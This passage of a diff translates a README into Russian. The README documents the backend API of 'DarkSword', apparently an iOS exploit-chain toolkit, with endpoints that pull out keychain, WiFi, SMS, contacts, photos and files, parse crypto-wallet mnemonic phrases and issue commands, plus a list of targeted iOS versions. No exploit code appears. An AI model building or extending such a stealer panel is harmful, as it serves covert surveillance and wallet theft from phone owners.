+| DELETE | `/api/exfil/{id}` | Удаление данных |
+| GET | `/api/exfil/keychain` | Данные Keychain |
+| GET | `/api/exfil/wifi` | Данные WiFi |
+| GET | `/api/exfil/contacts` | Контакты |
 | GET | `/api/exfil/sms` | SMS |
-| GET | `/api/exfil/calls` | Call history |
-| GET | `/api/exfil/photos` | Photos |
-| GET | `/api/exfil/files` | Files |
+| GET | `/api/exfil/calls` | История вызовов |
+| GET | `/api/exfil/photos` | Фотографии |
+| GET | `/api/exfil/files` | Файлы |
 
-### Wallets
-| Method | Path | Description |
+### Интерфейсы кошельков
+| Метод | Путь | Описание |
 |-----|------|------|
-| GET | `/api/wallets/types` | Get wallet types |
-| GET | `/api/wallets` | Get wallets data |
-| GET | `/api/wallets/stats` | Statistics |
-| GET | `/api/wallets/{id}` | Wallet details |
-| GET | `/api/wallets/{id}/download` | Download file |
-| GET | `/api/wallets/mnemonic/{id}` | Parse mnemonic phrase |
-| POST | `/api/wallets/scan` | Scan wallets |
-| DELETE | `/api/wallets/{id}` | Delete data |
+| GET | `/api/wallets/types` | Получение типов кошельков |
+| GET | `/api/wallets` | Получение данных кошельков |
+| GET | `/api/wallets/stats` | Статистика |
+| GET | `/api/wallets/{id}` | Детали кошелька |
+| GET | `/api/wallets/{id}/download` | Скачивание файла |
+| GET | `/api/wallets/mnemonic/{id}` | Разбор мнемонической фразы |
+| POST | `/api/wallets/scan` | Сканирование кошелька |
+| DELETE | `/api/wallets/{id}` | Удаление данных |
 
-### Commands
-| Method | Path | Description |
+### Интерфейсы команд
+| Метод | Путь | Описание |
 |-----|------|------|
-| POST | `/api/commands` | Create command |
-| GET | `/api/commands` | Get commands list |
-| POST | `/api/commands/{id}/retry` | Retry command |
-| DELETE | `/api/commands/{id}` | Delete command |
+| POST | `/api/commands` | Создание команды |
+| GET | `/api/commands` | Получение списка команд |
+| POST | `/api/commands/{id}/retry` | Повтор команды |
+| DELETE | `/api/commands/{id}` | Удаление команды |
 
-### Settings
-| Method | Path | Description |
+### Интерфейсы настроек
+| Метод | Путь | Описание |
 |-----|------|------|
-| GET | `/api/settings` | Get settings |
-| PUT | `/api/settings` | Update settings |
+| GET | `/api/settings` | Получение настроек |
+| PUT | `/api/settings` | Обновление настроек |
 
-### Audit
-| Method | Path | Description |
+### Интерфейсы аудита
+| Метод | Путь | Описание |
 |-----|------|------|
-| GET | `/api/audit` | Get audit logs |
+| GET | `/api/audit` | Получение журнала аудита |
 
-### Notifications
-| Method | Path | Description |
+### Интерфейсы уведомлений
+| Метод | Путь | Описание |
 |-----|------|------|
-| GET | `/api/notifications` | Get notifications list |
-| PUT | `/api/notifications/{id}` | Mark as read |
+| GET | `/api/notifications` | Получение списка уведомлений |
+| PUT | `/api/notifications/{id}` | Отметить как прочитанное |
 
-## Supported iOS Versions
+## Поддерживаемые версии iOS
 
 - iOS 18.4
 - iOS 18.5
@@ -576,16 +574,13 @@ DarkSword/
 - iOS 18.6.1
 - iOS 18.6.2
 - iOS 18.7
-- iOS 26.0
-- iOS 26.0.1
-- iOS 26.1
 
-## References
+## Справочные материалы
 
 - [Google Threat Intelligence - DarkSword iOS Exploit Chain](https://cloud.google.com/blog/topics/threat-intelligence/darksword-ios-exploit-chain)
 - [DarkSword-RCE GitHub](https://github.com/htimesnine/DarkSword-RCE)
 - [darksword-kexploit GitHub](https://github.com/opa334/darksword-kexploit)
 
-## License
+## Лицензия
 
-MIT License - For educational and authorized security testing purposes only.
+MIT License — только для образовательных целей и авторизованного тестирования безопасности.
